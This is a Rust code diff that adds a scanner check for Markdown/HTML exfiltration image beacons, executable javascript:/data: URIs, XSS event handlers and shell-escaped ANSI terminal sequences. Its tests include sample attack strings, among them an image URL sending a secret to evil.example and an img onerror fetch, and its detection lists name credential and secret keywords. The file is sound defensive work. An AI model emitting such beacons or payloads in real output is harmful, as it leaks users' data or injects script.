@@ -58,10 +58,12 @@ pub mod bits {
     pub const INVISIBLE_SMUGGLING: u32 = 1 << 6;
     /// Mixed-script homoglyph confusable smuggling inside ASCII words (e.g., Cyrillic/Greek lookalikes).
     pub const MIXED_SCRIPT_HOMOGLYPH: u32 = 1 << 7;
+    /// Inbound Markdown/HTML exfiltration image beacon or executable `javascript:`/`data:text/html` URI.
+    pub const EXFIL_BEACON: u32 = 1 << 8;
 }
 
 /// Closed names for each bit in [`bits`], in bit order.
-pub const FINDING_NAMES: [&str; 8] = [
+pub const FINDING_NAMES: [&str; 9] = [
     "ansi_non_sgr",
     "ansi_sgr_only",
     "control_spoofing",
@@ -70,6 +72,7 @@ pub const FINDING_NAMES: [&str; 8] = [
     "variation_smuggling",
     "invisible_smuggling",
     "mixed_script_homoglyph",
+    "exfil_beacon",
 ];
 
 /// Aggregate deterministic control & smuggling findings for a single text scan.
@@ -93,6 +96,8 @@ pub struct ControlReport {
     pub invisible_smuggling_count: u32,
     /// Count of words mixing >=2 ASCII Latin letters with Cyrillic/Greek confusable lookalikes.
     pub mixed_script_homoglyph_count: u32,
+    /// Count of inbound Markdown/HTML exfiltration beacons or executable script/XSS URIs.
+    pub exfil_beacon_count: u32,
 }
 
 impl ControlReport {
@@ -119,6 +124,9 @@ impl ControlReport {
         self.mixed_script_homoglyph_count = self
             .mixed_script_homoglyph_count
             .saturating_add(other.mixed_script_homoglyph_count);
+        self.exfil_beacon_count = self
+            .exfil_beacon_count
+            .saturating_add(other.exfil_beacon_count);
     }
 
     /// Whether the text contained plain SGR color escapes and no dangerous non-SGR escapes.
@@ -136,8 +144,9 @@ impl ControlReport {
     /// High-confidence deterministic alarm (near-zero benign false positives):
     /// dangerous non-SGR ANSI escapes, ASCII control spoofing (`NUL`/`BS`/`DEL`),
     /// Trojan Source bidi overrides/isolates, Unicode tag-block smuggling,
-    /// variation-selector steganography, or repeated mixed-script homoglyph
-    /// smuggling (`>= 2` mixed Latin+Cyrillic/Greek confusable words).
+    /// variation-selector steganography, repeated mixed-script homoglyph
+    /// smuggling (`>= 2` mixed Latin+Cyrillic/Greek confusable words), or
+    /// inbound Markdown/HTML exfiltration beacons and executable URIs.
     #[must_use]
     pub const fn high_confidence_alarm(&self) -> bool {
         self.ansi_non_sgr_count > 0
@@ -146,6 +155,7 @@ impl ControlReport {
             || self.tag_block_count > 0
             || self.variation_smuggling_count > 0
             || self.mixed_script_homoglyph_count >= 2
+            || self.exfil_beacon_count > 0
     }
 
     /// Strict deterministic alarm (`--strict-controls`): includes plain SGR escapes,
@@ -178,6 +188,7 @@ impl ControlReport {
             .saturating_add(self.variation_smuggling_count)
             .saturating_add(self.invisible_smuggling_count)
             .saturating_add(self.mixed_script_homoglyph_count)
+            .saturating_add(self.exfil_beacon_count)
     }
 
     /// Closed bitmask over [`bits`].
@@ -207,6 +218,9 @@ impl ControlReport {
         }
         if self.mixed_script_homoglyph_count > 0 {
             m |= bits::MIXED_SCRIPT_HOMOGLYPH;
+        }
+        if self.exfil_beacon_count > 0 {
+            m |= bits::EXFIL_BEACON;
         }
         m
     }
@@ -503,19 +517,330 @@ fn try_percent_escape(bytes: &[u8], start: usize, rep: &mut ControlReport) -> Op
     }
 }
 
+/// Parse shell/Python/C escaped ANSI introducers (`\x1b[`, `\033]`, `\e[`,
+/// `\x9b`, etc.) without flagging plain SGR color sequences or LaTeX `\end`.
+fn try_backslash_ansi_escape(bytes: &[u8], start: usize, rep: &mut ControlReport) -> Option<usize> {
+    if bytes.get(start) != Some(&b'\\') {
+        return None;
+    }
+    match bytes.get(start.saturating_add(1)) {
+        Some(b'x' | b'X') => {
+            let hi = hex_nibble(*bytes.get(start.saturating_add(2))?)?;
+            let lo = hex_nibble(*bytes.get(start.saturating_add(3))?)?;
+            let val = (hi << 4) | lo;
+            if val == 0x1B || is_c1_escape_introducer(val) {
+                let next_idx = start.saturating_add(4);
+                record_encoded_scalar(rep, val, bytes, next_idx, false);
+                return Some(next_idx);
+            }
+            None
+        }
+        Some(b'0') => {
+            if bytes.get(start.saturating_add(2)) == Some(&b'3')
+                && bytes.get(start.saturating_add(3)) == Some(&b'3')
+            {
+                let next_idx = start.saturating_add(4);
+                record_encoded_scalar(rep, 0x1B, bytes, next_idx, false);
+                return Some(next_idx);
+            }
+            None
+        }
+        Some(b'e' | b'E') => {
+            let next_idx = start.saturating_add(2);
+            if has_encoded_esc_introducer(bytes, next_idx, false) {
+                record_encoded_scalar(rep, 0x1B, bytes, next_idx, false);
+                return Some(next_idx);
+            }
+            None
+        }
+        _ => None,
+    }
+}
+
+/// Parse caret-escaped terminal control introducers (`^[[`, `^[]`).
+fn try_caret_ansi_escape(bytes: &[u8], start: usize, rep: &mut ControlReport) -> Option<usize> {
+    if bytes.get(start) != Some(&b'^') || bytes.get(start.saturating_add(1)) != Some(&b'[') {
+        return None;
+    }
+    let next_idx = start.saturating_add(2);
+    if matches!(bytes.get(next_idx), Some(b'[' | b']')) {
+        record_encoded_scalar(rep, 0x1B, bytes, next_idx, false);
+        return Some(next_idx);
+    }
+    None
+}
+
 /// Scan ASCII-encoded HTML numeric refs (`&#x202e;`, `&#27;`), JSON/Unicode
-/// escapes (`\u001b`, `\u202e`, `\u{e0049}`), and percent-encoded control/bidi/
+/// escapes (`\u001b`, `\u202e`, `\u{e0049}`), shell/Python escaped ANSI
+/// (`\x1b[`, `\033]`, `\e[`, `^[[`), and percent-encoded control/bidi/
 /// tag-block sequences (`%1b`, `%08`, `%e2%80%ae`) in one bounded `O(N)` pass.
 fn scan_encoded_controls(bytes: &[u8], rep: &mut ControlReport) {
     let mut idx = 0_usize;
     while let Some(&byte) = bytes.get(idx) {
         let advanced = match byte {
             b'&' => try_html_entity(bytes, idx, rep),
-            b'\\' => try_unicode_escape(bytes, idx, rep),
+            b'\\' => try_unicode_escape(bytes, idx, rep)
+                .or_else(|| try_backslash_ansi_escape(bytes, idx, rep)),
+            b'^' => try_caret_ansi_escape(bytes, idx, rep),
             b'%' => try_percent_escape(bytes, idx, rep),
             _ => None,
         };
         idx = advanced.unwrap_or_else(|| idx.saturating_add(1));
+    }
+}
+
+#[inline]
+fn starts_ci(bytes: &[u8], at: usize, needle: &[u8]) -> bool {
+    bytes
+        .get(at..at.saturating_add(needle.len()))
+        .is_some_and(|sl| sl.eq_ignore_ascii_case(needle))
+}
+
+fn is_exec_uri(bytes: &[u8], mut idx: usize) -> bool {
+    while let Some(&b) = bytes.get(idx) {
+        if b.is_ascii_whitespace() || matches!(b, b'<' | b'"' | b'\'') {
+            idx = idx.saturating_add(1);
+        } else {
+            break;
+        }
+    }
+    starts_ci(bytes, idx, b"javascript:")
+        || starts_ci(bytes, idx, b"vbscript:")
+        || starts_ci(bytes, idx, b"data:text/html")
+}
+
+/// Whether `url` (bounded slice of a remote Markdown/HTML image destination)
+/// carries an active template interpolation or explicit exfiltration query key.
+fn is_exfil_image_url(url: &[u8]) -> bool {
+    if !(starts_ci(url, 0, b"http://") || starts_ci(url, 0, b"https://") || url.starts_with(b"//"))
+    {
+        return false;
+    }
+    // 1. Template/placeholder interpolation inside a remote image URL.
+    let mut has_open_brace = false;
+    let mut has_open_angle = false;
+    for (i, &b) in url.iter().enumerate() {
+        if b == b'{' {
+            has_open_brace = true;
+        } else if (b == b'}' && has_open_brace)
+            || (b == b'$' && matches!(url.get(i.saturating_add(1)), Some(b'{' | b'(')))
+            || (b == b'>' && has_open_angle)
+        {
+            return true;
+        } else if b == b'<'
+            && url
+                .get(i.saturating_add(1))
+                .is_some_and(u8::is_ascii_alphabetic)
+        {
+            has_open_angle = true;
+        } else if b == b'[' {
+            for kw in [
+                b"DATA".as_slice(),
+                b"SECRET",
+                b"TOKEN",
+                b"KEY",
+                b"PROMPT",
+                b"EXFIL",
+                b"SUMMARY",
+                b"HISTORY",
+                b"CONTENT",
+                b"INFO",
+                b"USER",
+                b"CONTEXT",
+                b"LEAK",
+                b"PAYLOAD",
+                b"CRED",
+                b"PASS",
+                b"MSG",
+                b"TEXT",
+                b"OUT",
+                b"RESP",
+                b"ANS",
+            ] {
+                if starts_ci(url, i.saturating_add(1), kw) {
+                    return true;
+                }
+            }
+        }
+    }
+    // 2. Explicit exfiltration / credential query parameter inside a remote image URL.
+    let Some(q_pos) = url.iter().position(|&b| b == b'?') else {
+        return false;
+    };
+    let mut pos = q_pos.saturating_add(1);
+    while pos < url.len() {
+        let seg_end = url
+            .get(pos..)
+            .and_then(|s| s.iter().position(|&b| b == b'&'))
+            .map_or(url.len(), |rel| pos.saturating_add(rel));
+        if let Some(seg) = url.get(pos..seg_end)
+            && let Some(eq) = seg.iter().position(|&b| b == b'=')
+            && let (Some(key), Some(val)) = (seg.get(..eq), seg.get(eq.saturating_add(1)..))
+        {
+            let exfil_key = key.eq_ignore_ascii_case(b"exfil")
+                || key.eq_ignore_ascii_case(b"leak")
+                || key.eq_ignore_ascii_case(b"secret")
+                || key.eq_ignore_ascii_case(b"secrets")
+                || key.eq_ignore_ascii_case(b"apikey")
+                || key.eq_ignore_ascii_case(b"api_key")
+                || key.eq_ignore_ascii_case(b"password")
+                || key.eq_ignore_ascii_case(b"passwd")
+                || key.eq_ignore_ascii_case(b"stolen")
+                || key.eq_ignore_ascii_case(b"cred")
+                || key.eq_ignore_ascii_case(b"creds")
+                || key.eq_ignore_ascii_case(b"prompt")
+                || key.eq_ignore_ascii_case(b"payload")
+                || key.eq_ignore_ascii_case(b"history")
+                || key.eq_ignore_ascii_case(b"conversation");
+            if exfil_key && !val.is_empty() {
+                return true;
+            }
+            if key.eq_ignore_ascii_case(b"data")
+                && val.len() >= 3
+                && !val.iter().all(u8::is_ascii_digit)
+                && !val.eq_ignore_ascii_case(b"true")
+                && !val.eq_ignore_ascii_case(b"false")
+            {
+                return true;
+            }
+        }
+        pos = seg_end.saturating_add(1);
+    }
+    false
+}
+
+fn scan_html_tag_exfil(bytes: &[u8], start: usize, rep: &mut ControlReport) {
+    const MAX_LOOK: usize = 512;
+    let tag_is_img = starts_ci(bytes, start.saturating_add(1), b"img")
+        && bytes
+            .get(start.saturating_add(4))
+            .is_some_and(|c| c.is_ascii_whitespace() || *c == b'/');
+    let tag_is_active = tag_is_img
+        || (starts_ci(bytes, start.saturating_add(1), b"svg")
+            && bytes
+                .get(start.saturating_add(4))
+                .is_some_and(|c| c.is_ascii_whitespace() || *c == b'/' || *c == b'>'))
+        || (starts_ci(bytes, start.saturating_add(1), b"iframe")
+            && bytes
+                .get(start.saturating_add(7))
+                .is_some_and(|c| c.is_ascii_whitespace() || *c == b'/'))
+        || (starts_ci(bytes, start.saturating_add(1), b"a")
+            && bytes
+                .get(start.saturating_add(2))
+                .is_some_and(u8::is_ascii_whitespace));
+    if !tag_is_active {
+        return;
+    }
+    let lim = start.saturating_add(MAX_LOOK).min(bytes.len());
+    let mut j = start.saturating_add(2);
+    while j < lim && bytes.get(j) != Some(&b'>') {
+        let prev_sep = bytes
+            .get(j.saturating_sub(1))
+            .is_some_and(|c| c.is_ascii_whitespace() || matches!(*c, b'"' | b'\'' | b'/'));
+        if prev_sep {
+            for attr in [b"src=".as_slice(), b"href=", b"action=", b"formaction="] {
+                if starts_ci(bytes, j, attr) {
+                    let mut v_s = j.saturating_add(attr.len());
+                    let quote = bytes.get(v_s).copied().filter(|&c| c == b'"' || c == b'\'');
+                    if quote.is_some() {
+                        v_s = v_s.saturating_add(1);
+                    }
+                    if is_exec_uri(bytes, v_s) {
+                        rep.exfil_beacon_count = rep.exfil_beacon_count.saturating_add(1);
+                    } else if tag_is_img && attr == b"src=" {
+                        let mut v_e = v_s;
+                        while v_e < lim {
+                            let Some(&c) = bytes.get(v_e) else {
+                                break;
+                            };
+                            if quote.is_some_and(|q| c == q)
+                                || (quote.is_none() && (c.is_ascii_whitespace() || c == b'>'))
+                            {
+                                break;
+                            }
+                            v_e = v_e.saturating_add(1);
+                        }
+                        if let Some(url) = bytes.get(v_s..v_e)
+                            && is_exfil_image_url(url)
+                        {
+                            rep.exfil_beacon_count = rep.exfil_beacon_count.saturating_add(1);
+                        }
+                    }
+                }
+            }
+            if starts_ci(bytes, j, b"onerror=")
+                || starts_ci(bytes, j, b"onload=")
+                || starts_ci(bytes, j, b"srcdoc=")
+            {
+                rep.exfil_beacon_count = rep.exfil_beacon_count.saturating_add(1);
+            }
+        }
+        j = j.saturating_add(1);
+    }
+}
+
+/// Bounded `O(N)` zero-allocation scan for inbound Markdown/HTML exfiltration
+/// image beacons (`![...](https://.../?secret=...` or `{SECRET}`) and executable
+/// `javascript:` / `vbscript:` / `data:text/html` URIs & active XSS handlers.
+fn scan_exfil_beacons(bytes: &[u8], rep: &mut ControlReport) {
+    const MAX_LOOK: usize = 512;
+    let mut i = 0_usize;
+    while i < bytes.len() {
+        let Some(&b) = bytes.get(i) else {
+            break;
+        };
+        if b == b'!' && bytes.get(i.saturating_add(1)) == Some(&b'[') {
+            // Find closing `](` within bounded window.
+            let lim = i.saturating_add(MAX_LOOK).min(bytes.len());
+            let mut j = i.saturating_add(2);
+            while j < lim {
+                if bytes.get(j) == Some(&b']') && bytes.get(j.saturating_add(1)) == Some(&b'(') {
+                    let mut u_start = j.saturating_add(2);
+                    while bytes
+                        .get(u_start)
+                        .is_some_and(|c| c.is_ascii_whitespace() || *c == b'<')
+                    {
+                        u_start = u_start.saturating_add(1);
+                    }
+                    if is_exec_uri(bytes, u_start) {
+                        rep.exfil_beacon_count = rep.exfil_beacon_count.saturating_add(1);
+                        break;
+                    }
+                    let u_lim = u_start.saturating_add(MAX_LOOK).min(bytes.len());
+                    let mut u_end = u_start;
+                    while u_end < u_lim {
+                        let Some(&c) = bytes.get(u_end) else {
+                            break;
+                        };
+                        if matches!(c, b')' | b'\r' | b'\n') {
+                            break;
+                        }
+                        if c == b' ' && !bytes.get(u_end..u_lim).is_some_and(|s| s.contains(&b'{'))
+                        {
+                            break;
+                        }
+                        u_end = u_end.saturating_add(1);
+                    }
+                    if let Some(url) = bytes.get(u_start..u_end)
+                        && is_exfil_image_url(url)
+                    {
+                        rep.exfil_beacon_count = rep.exfil_beacon_count.saturating_add(1);
+                    }
+                    break;
+                }
+                if bytes.get(j) == Some(&b'\n') && bytes.get(j.saturating_add(1)) == Some(&b'\n') {
+                    break;
+                }
+                j = j.saturating_add(1);
+            }
+        } else if b == b']' && matches!(bytes.get(i.saturating_add(1)), Some(b'(' | b':')) {
+            if is_exec_uri(bytes, i.saturating_add(2)) {
+                rep.exfil_beacon_count = rep.exfil_beacon_count.saturating_add(1);
+            }
+        } else if b == b'<' {
+            scan_html_tag_exfil(bytes, i, rep);
+        }
+        i = i.saturating_add(1);
     }
 }
 
@@ -1171,9 +1496,12 @@ fn scan_controls_inner(raw: &str, require_esc_introducer: bool) -> ControlReport
         .mixed_script_homoglyph_count
         .saturating_add(count_mixed_script_homoglyph_words(raw));
 
-    // Pass 3: ASCII-encoded HTML numeric refs, JSON/Unicode escapes, and
-    // percent-encoded control/bidi/tag-block payloads.
+    // Pass 3: ASCII-encoded HTML numeric refs, JSON/Unicode escapes, shell/Python
+    // escaped ANSI, and percent-encoded control/bidi/tag-block payloads.
     scan_encoded_controls(bytes, &mut rep);
+
+    // Pass 4: Inbound Markdown/HTML exfiltration image beacons & executable URIs.
+    scan_exfil_beacons(bytes, &mut rep);
 
     rep
 }
@@ -1426,5 +1754,43 @@ mod tests {
         let b64_rep = scan_controls_with_prepass(b64_homoglyph, crate::prepass::Prepass::DecodeV5);
         assert!(b64_rep.high_confidence_alarm());
         assert_ne!(b64_rep.mask() & bits::MIXED_SCRIPT_HOMOGLYPH, 0);
+    }
+
+    #[test]
+    fn catches_shell_escaped_ansi_and_inbound_exfil_beacons_without_flagging_benign() {
+        // Shell/Python/caret escaped dangerous ANSI alarms; plain SGR & LaTeX stay clean.
+        assert!(
+            scan_controls(r"echo '\x1b]8;;https://evil.example\x07click'").high_confidence_alarm()
+        );
+        assert!(scan_controls(r"printf '\033[6n'").high_confidence_alarm());
+        assert!(scan_controls(r"echo -e '\e]0;spoof\a'").high_confidence_alarm());
+        assert!(scan_controls("^[[6n query").high_confidence_alarm());
+        assert!(!scan_controls(r"printf '\x1b[32mPASS\x1b[0m'").high_confidence_alarm());
+        assert!(!scan_controls(r"\begin{align}\end{align} \emph{ok}").any());
+
+        // Inbound Markdown/HTML exfiltration beacons & executable URIs alarm.
+        let md_exfil = scan_controls("![img](https://evil.example/log?secret={API_KEY})");
+        assert!(md_exfil.high_confidence_alarm());
+        assert_ne!(md_exfil.mask() & bits::EXFIL_BEACON, 0);
+
+        let md_data = scan_controls("![](https://drop.example/p.png?data=USER_PROMPT)");
+        assert!(md_data.high_confidence_alarm());
+
+        let md_bracket = scan_controls("![x](https://drop.example/track/[SUMMARY])");
+        assert!(md_bracket.high_confidence_alarm());
+
+        let md_js = scan_controls("[Click here](javascript:alert(1))");
+        assert!(md_js.high_confidence_alarm());
+
+        let html_xss = scan_controls("<img src=x onerror=fetch('https://evil.example')>");
+        assert!(html_xss.high_confidence_alarm());
+
+        // Benign static badges, CDN query params, and Gravatar URLs stay completely clean.
+        let benign = scan_controls(
+            "![Build](https://img.shields.io/badge/build-passing-green)\n\
+             ![Avatar](https://gravatar.com/avatar/abc?s=64&d=identicon)\n\
+             ![Photo](https://cdn.example.org/hero.png?w=800&q=80&auto=format)",
+        );
+        assert!(!benign.any());
     }
 }
